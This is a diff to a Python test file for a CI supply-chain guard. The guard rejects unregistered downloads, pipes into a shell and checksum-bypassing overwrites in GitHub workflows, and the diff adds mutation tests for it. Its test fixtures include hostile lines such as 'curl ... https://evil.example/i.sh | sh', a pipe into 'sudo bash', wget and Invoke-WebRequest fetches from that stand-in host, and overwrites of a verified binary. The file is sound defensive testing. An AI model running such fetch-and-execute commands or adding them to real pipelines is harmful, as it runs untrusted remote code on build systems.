@@ -28,10 +28,11 @@ def load_module_from_source(source: str):
 
 
 
-def expect_value_error(fn, message: str) -> None:
+def expect_value_error(fn, message: str, reason: str = "") -> None:
   try:
     fn()
-  except ValueError:
+  except ValueError as exc:
+    assert reason in str(exc), f"{message}: rejected for another reason: {exc}"
     return
   raise AssertionError(message)
 
@@ -164,8 +165,70 @@ def check_binaries(mod, cooling_src: str) -> None:
     ("releases/latest", "  - run: curl -fsSL https://github.com/a/b/releases/latest/download/x\n"),
   ):
     expect_value_error(lambda extra=extra: mod.parse_ci_binaries(with_lint(lambda t: t + extra)), f"{label} must fail")
+  expect_value_error(lambda: mod.parse_ci_binaries(with_lint(lambda t: t + "  - run: curl -fsSL https://github.com/a/b/releases/latest/download/x\n")),
+                     "releases/latest must fail for its own reason", "unpinned releases/latest")
   expect_value_error(lambda: mod.parse_ci_binaries({**texts, ".github/actions/x/action.yml": f"  - run: echo {'c' * 64} | sha256sum -c -\n"}),
                      "composite action checksum literal must fail")
+
+
+def check_downloads(mod) -> None:
+  # D-DOWNLOAD-ALLOWLIST (#987): every fetch is a registered download of its verified file or allowlisted.
+  lint = ".github/workflows/lint.yml"
+  texts = binary_texts(mod)
+  mod.parse_ci_binaries(texts)
+
+  def with_lint(fn):
+    return {**texts, lint: fn(texts[lint])}
+
+  for label, extra, reason in (
+    ("curl -o of an unregistered tool", "  - run: curl -fsSL -o /usr/local/bin/x https://github.com/a/b/releases/download/v1/x\n", "not a registered"),
+    ("wget -O", "  - run: wget -O /tmp/z https://evil.example/z\n", "not a registered"),
+    ("curl piped into sh", "  - run: curl -fsSL https://evil.example/i.sh | sh\n", "piped into a shell"),
+    ("curl piped into sudo bash", "  - run: curl -fsSL https://evil.example/i.sh | sudo bash -s\n", "piped into a shell"),
+    ("gh release download", "  - run: gh release download v1 -R a/b\n", "not a registered"),
+    ("Invoke-WebRequest", "  - run: Invoke-WebRequest https://evil.example/z -OutFile z\n", "not a registered"),
+    ("localhost allowlist entry does not cover a pipe", "  - run: curl -s -o /dev/null -w '%{http_code}' http://localhost:3000/api/health/live | sh\n", "piped into a shell"),
+  ):
+    expect_value_error(lambda extra=extra: mod.parse_ci_binaries(with_lint(lambda t: t + extra)), f"{label} must fail", reason)
+  expect_value_error(lambda: mod.parse_ci_binaries({**texts, ".github/actions/x/action.yml": "  - run: curl -fsSL https://evil.example/i | bash\n"}),
+                     "composite action fetch must fail", "piped into a shell")
+  # the registered download must be the single, un-extended command of its verified file
+  yq = mod.CI_BINARIES["yq"]
+  url = f"https://github.com/{yq['repo']}/releases/download/${{{yq['version_var']}}}/asset-${{{yq['version_var']}}}.tgz"
+  expect_value_error(lambda: mod.parse_ci_binaries(with_lint(lambda t: t.replace(f'"{url}"', f'"{url}" https://evil.example/e', 1))),
+                     "a second URL on the registered download must fail", "not a registered")
+  expect_value_error(lambda: mod.parse_ci_binaries(with_lint(lambda t: t.replace("        run: |\n", "        run: |\n          curl -fsSL -o /tmp/pre.bin https://evil.example/pre\n", 1))),
+                     "an unregistered fetch before a registered one must fail", "not a registered")
+  # download and check must share a step
+  expect_value_error(lambda: mod.parse_ci_binaries(with_lint(lambda t: t.replace("        run: |\n          curl -fsSL -o /tmp/YQ_VERSION.bin", "      - name: split\n        run: |\n          curl -fsSL -o /tmp/YQ_VERSION.bin", 1)
+                                                      .replace('          echo "${YQ_SHA256}', '      - name: check\n        run: |\n          true\n          true\n          true\n          echo "${YQ_SHA256}', 1))),
+                     "download and check in different steps must fail", "same step")
+  # verified file overwritten after its check
+  chk = f'          echo "${{{yq["sha_var"]}}}  /tmp/{yq["version_var"]}.bin" | sha256sum -c -\n'
+  assert chk in texts[lint], "fixture check line drifted"
+  for label, cmd in (
+    ("redirect", "echo evil > /tmp/YQ_VERSION.bin"),
+    ("cp onto it", "cp /tmp/other /tmp/YQ_VERSION.bin"),
+    ("mv onto it", "mv /tmp/other /tmp/YQ_VERSION.bin"),
+    ("tee", "echo evil | tee /tmp/YQ_VERSION.bin"),
+  ):
+    expect_value_error(lambda cmd=cmd: mod.parse_ci_binaries(with_lint(lambda t: t.replace(chk, chk + f"          {cmd}\n", 1))),
+                       f"{label} after the check must fail", "overwritten after its sha256sum")
+  mod.parse_ci_binaries(with_lint(lambda t: t.replace(chk, chk + "          sudo install -m 0755 /tmp/YQ_VERSION.bin /usr/local/bin/yq\n", 1)))
+  # allowlist: reason mandatory, entry scoped to its workflow and exact command
+  saved = mod.CI_FETCH_ALLOWLIST
+  extra = "  - run: curl -fsS http://localhost:8080/healthz\n"
+  try:
+    mod.CI_FETCH_ALLOWLIST = saved + [(lint, r"curl -fsS http://localhost:8080/healthz", "local health probe")]
+    mod.parse_ci_binaries(with_lint(lambda t: t + extra))
+    mod.CI_FETCH_ALLOWLIST = saved + [(".github/workflows/other.yml", r"curl -fsS http://localhost:8080/healthz", "local health probe")]
+    expect_value_error(lambda: mod.parse_ci_binaries(with_lint(lambda t: t + extra)), "allowlist entry of another workflow must not apply", "not in CI_FETCH_ALLOWLIST")
+    for reason in ("", "  "):
+      mod.CI_FETCH_ALLOWLIST = saved + [(lint, r"curl -fsS http://localhost:8080/healthz", reason)]
+      expect_value_error(lambda: mod.parse_ci_binaries(with_lint(lambda t: t + extra)), "allowlist entry with an empty reason must fail", "empty or invalid reason")
+  finally:
+    mod.CI_FETCH_ALLOWLIST = saved
+  assert saved and all(r.strip() for _, _, r in saved), "shipped allowlist entries need a reason"
 
 
 def check(cooling_src: str, lint_src: str, dependabot_src: str) -> None:
@@ -295,6 +358,12 @@ def check(cooling_src: str, lint_src: str, dependabot_src: str) -> None:
     check_binaries(mod, cooling_src)
   except (ValueError, KeyError) as exc:
     raise AssertionError(f"pinned CI binary checks crashed instead of asserting: {exc!r}") from exc
+  try:
+    check_downloads(mod)
+  except Exception as exc:
+    if isinstance(exc, AssertionError):
+      raise
+    raise AssertionError(f"CI download guard checks crashed instead of asserting: {exc!r}") from exc
 
 
   wf = yaml.safe_load(lint_src)
@@ -330,6 +399,11 @@ def check(cooling_src: str, lint_src: str, dependabot_src: str) -> None:
   assert ("pip", "/.github/requirements") in dirs, "dependabot missing pip /.github/requirements"
   assert not any(isinstance(u, dict) and "cooldown" in u for u in updates), \
     "dependabot.yml must not set cooldown (breaks transitive updates)"
+
+
+def once(src: str, old: str, new: str) -> str:
+  assert src.count(old) == 1, f"mutation target must occur exactly once, found {src.count(old)}: {old!r}"
+  return src.replace(old, new, 1)
 
 
 MUTATIONS = {
@@ -410,7 +484,7 @@ MUTATIONS = {
     c.replace(' or rel.get("draft") is True', "", 1), l, d,
   ),
   "binary download URL binding removed": lambda c, l, d: (
-    c.replace("if not urls[0].startswith(prefix):", "if False:", 1), l, d,
+    c.replace("if not url.startswith(prefix):", "if False:", 1), l, d,
   ),
   "binary download URL accepts any github repo": lambda c, l, d: (
     c.replace('prefix = spec.get("url_prefix") or f"https://github.com/{spec[\'repo\']}/releases/download/${{{spec[\'version_var\']}}}/"', 'prefix = spec.get("url_prefix") or "https://github.com/"', 1), l, d,
@@ -453,6 +527,39 @@ MUTATIONS = {
   ),
   "workflow scan not recursive": lambda c, l, d: (
     c.replace(".rglob(", ".glob(", 1), l, d,
+  ),
+  "download scan removed": lambda c, l, d: (
+    once(c, "    _scan_downloads(path, text)\n", ""), l, d,
+  ),
+  "unlisted fetch accepted (allowlist match always true)": lambda c, l, d: (
+    once(c, "if any(re.fullmatch(rx, seg.strip()) for rx, _ in allow):", "if True:"), l, d,
+  ),
+  "allowlist entries of other workflows apply": lambda c, l, d: (
+    once(c, "for wf, rx, reason in CI_FETCH_ALLOWLIST if wf == path]", "for wf, rx, reason in CI_FETCH_ALLOWLIST]"), l, d,
+  ),
+  "allowlist empty reason accepted": lambda c, l, d: (
+    once(c, 'raise ValueError(f"CI_FETCH_ALLOWLIST entry for {wf} has an empty or invalid reason: {rx!r}")', "continue"), l, d,
+  ),
+  "pipe into a shell not named": lambda c, l, d: (
+    once(c, "if SHELL_PIPE_RE.search(line) else", "if False else"), l, d,
+  ),
+  "registered download may carry a second URL": lambda c, l, d: (
+    once(c, "and len(urls) == 1 and ", "and "), l, d,
+  ),
+  "download and check may be in different steps": lambda c, l, d: (
+    once(c, " or d[0] != c[0] or d[1] >= c[1]:", " or d[1] >= c[1]:"), l, d,
+  ),
+  "post-verify overwrite check removed": lambda c, l, d: (
+    once(c, "if _writes_to(line, f):", "if False:"), l, d,
+  ),
+  "post-verify redirect not detected": lambda c, l, d: (
+    once(c, 'if re.search(r">{1,2}\\s*" + q', 'if False and re.search(r">{1,2}\\s*" + q'), l, d,
+  ),
+  "post-verify cp/mv destination not detected": lambda c, l, d: (
+    once(c, "if args and args[-1] == f:", "if False:"), l, d,
+  ),
+  "post-verify tee not detected": lambda c, l, d: (
+    once(c, 'if re.search(r"(?<![\\w-])(?:tee|truncate|dd)', 'if False and re.search(r"(?<![\\w-])(?:tee|truncate|dd)'), l, d,
   ),
   "gate step GITHUB_TOKEN removed": lambda c, l, d: (
     c, l.replace("GITHUB_TOKEN: ${{ github.token }}", "UNUSED: x", 1), d,
